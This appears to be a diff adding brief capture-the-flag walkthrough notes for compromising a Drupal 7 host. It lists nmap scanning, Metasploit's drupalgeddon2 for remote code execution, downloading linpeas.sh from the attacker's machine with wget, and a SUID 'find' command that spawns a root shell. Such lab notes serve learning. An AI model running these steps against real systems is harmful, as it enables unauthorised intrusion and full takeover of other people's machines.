@@ -1,0 +1,13 @@
+nmap <ip> -p- : 22 80 
+
+nmap <ip> -p 22,80 -A -T4 : find the website is drupal7
+
+search the drup with msfconsole and use the script named "drupalgeddon2" to rce
+
+
+	
+get the shell and transport the linpeas.sh to the server(client "python3 -m http.server 80" / server "wget <client ip>/linpeas.sh" in the /tmp)
+
+"chmod 777 linpeas.sh" and execute it and than get the vuln point is the tool "find" (SUID)
+
+use the command "find . -exec /bin/sh \; -quit" to Elevate privileges
